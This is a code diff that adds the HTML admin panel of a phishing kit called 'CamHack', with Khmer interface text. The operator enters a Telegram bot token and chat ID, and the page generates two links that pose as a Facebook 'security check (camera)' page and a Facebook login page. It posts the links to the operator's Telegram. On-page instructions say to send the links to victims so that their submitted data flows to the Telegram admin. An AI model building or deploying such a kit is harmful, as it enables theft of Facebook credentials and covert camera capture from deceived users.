@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>CamHack Admin Setup - Phishing Link Generator</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: Arial, sans-serif; }
+        body { background: #0d1117; color: #f0f6fc; padding: 20px; }
+        .container { max-width: 800px; margin: 0 auto; background: #161b22; padding: 30px; border-radius: 12px; border: 1px solid #30363d; }
+        h1 { color: #ff6b6b; margin-bottom: 20px; text-align: center; }
+        .subtitle { color: #8b949e; text-align: center; margin-bottom: 30px; }
+        .form-group { margin-bottom: 20px; }
+        label { display: block; margin-bottom: 8px; color: #c9d1d9; font-weight: bold; }
+        input { width: 100%; padding: 12px; background: #0d1117; border: 1px solid #30363d; border-radius: 6px; color: #f0f6fc; font-size: 16px; }
+        button { background: #238636; color: white; border: none; padding: 14px; width: 100%; border-radius: 6px; font-size: 18px; cursor: pointer; margin-top: 10px; }
+        button:hover { background: #2ea043; }
+        .link-box { background: #0d1117; border: 1px solid #30363d; padding: 15px; border-radius: 6px; margin-top: 20px; word-break: break-all; color: #58a6ff; }
+        .hidden { display: none; }
+        .success { color: #3fb950; font-weight: bold; }
+        .error { color: #f85149; font-weight: bold; }
+        .info { color: #8b949e; font-size: 14px; margin-top: 5px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🕸️ CamHack Phishing Admin Panel</h1>
+        <p class="subtitle">បញ្ចូល Token និង Admin ID Telegram របស់អ្នក។ ប្រព័ន្ធនឹងបង្កើត Link Phishing ពីរនិងផ្ញើទៅ Admin ដោយស្វ័យប្រវត្តិ។</p>
+        
+        <div class="form-group">
+            <label for="botToken">Telegram Bot Token</label>
+            <input type="text" id="botToken" placeholder="ឧទាហរណ៍: 1234567890:ABCDEFGhijklmnopQRSTUVWXYZ" />
+            <p class="info">បង្កើត Bot តាម @BotFather និងយក Token ពីគាត់។</p>
+        </div>
+        
+        <div class="form-group">
+            <label for="adminId">Telegram Admin Chat ID</label>
+            <input type="text" id="adminId" placeholder="ឧទាហរណ៍: 987654321" />
+            <p class="info">សួរ @userinfobot ដើម្បីទទួល Chat ID របស់អ្នក។</p>
+        </div>
+
+        <button onclick="generateLinks()">🔥 បង្កើត & ផ្ញើ Phishing Links</button>
+
+        <div id="result" class="hidden">
+            <h2 class="success">✅ បង្កើត & ផ្ញើដោយជោគជ័យ!</h2>
+            <p>Link Phishing ទាំងពីរត្រូវបានផ្ញើទៅ Telegram Admin រួចរាល់។</p>
+            
+            <div class="form-group">
+                <label>🔗 Facebook Security Check (Camera) Phishing Link</label>
+                <div class="link-box" id="link1">កំពុងបង្កើត...</div>
+                <button onclick="copyLink('link1')">📋 ចម្លង Link ទី ១</button>
+            </div>
+
+            <div class="form-group">
+                <label>🔗 Facebook Login Phishing Link</label>
+                <div class="link-box" id="link2">កំពុងបង្កើត...</div>
+                <button onclick="copyLink('link2')">📋 ចម្លង Link ទី ២</button>
+            </div>
+
+            <p class="info">ផ្ញើ Link ទាំងនេះទៅជនរងគ្រោះ។ នៅពេលគេចុច និងបំពេញព័ត៌មាន ទិន្នន័យនឹងហូរចូលទៅ Telegram Admin ភ្លាម។</p>
+        </div>
+
+        <div id="error" class="error hidden"></div>
+    </div>
+
+    <script>
+        const TELEGRAM_API = 'https://api.telegram.org/bot';
+
+        function generateLinks() {
+            const botToken = document.getElementById('botToken').value.trim();
+            const adminId = document.getElementById('adminId').value.trim();
+
+            if (!botToken || !adminId) {
+                showError('សូមបញ្ចូល Token និង Admin ID ឲ្យពេញលេញ!');
+                return;
+            }
+
+            // បង្កើត phishing links ពីរប្រភេទ
+            const baseUrl = window.location.origin + window.location.pathname.replace('index.html', '');
+            const link1 = `${baseUrl}fb_camera_phish.html?token=${encodeURIComponent(botToken)}&admin=${encodeURIComponent(adminId)}`;
+            const link2 = `${baseUrl}fb_login_phish.html?token=${encodeURIComponent(botToken)}&admin=${encodeURIComponent(adminId)}`;
+
+            // បង្ហាញលីន
+            document.getElementById('link1').textContent = link1;
+            document.getElementById('link2').textContent = link2;
+            document.getElementById('result').classList.remove('hidden');
+
+            // ផ្ញើទៅ Telegram Admin
+            sendToTelegram(botToken, adminId, link1, link2);
+        }
+
+        function sendToTelegram(botToken, adminId, link1, link2) {
+            const message = `🔰 *CamHack Phishing Links Activated* 🔰\n\n`
+                + `📸 *Camera Phishing Link:*\n\`${link1}\`\n\n`
+                + `🔐 *Login Phishing Link:*\n\`${link2}\`\n\n`
+                + `ផ្ញើ Link ទាំងនេះទៅជនរងគ្រោះ។ នៅពេលគេចុច និងបំពេញព័ត៌មាន ទិន្នន័យនឹងហូរមកអ្នកភ្លាម។`;
+
+            const url = `${TELEGRAM_API}${botToken}/sendMessage`;
+            const payload = {
+                chat_id: adminId,
+                text: message,
+                parse_mode: 'Markdown'
+            };
+
+            fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (!data.ok) {
+                    console.error('Telegram error:', data);
+                }
+            })
+            .catch(err => console.error('Failed to send to Telegram:', err));
+        }
+
+        function copyLink(id) {
+            const text = document.getElementById(id).textContent;
+            navigator.clipboard.writeText(text)
+                .then(() => alert('✅ ចម្លង Link បានជោគជ័យ!'))
+                .catch(err => showError('មិនអាចចម្លងបាន: ' + err));
+        }
+
+        function showError(msg) {
+            const errDiv = document.getElementById('error');
+            errDiv.textContent = '❌ ' + msg;
+            errDiv.classList.remove('hidden');
+        }
+    </script>
+</body>
+</html>
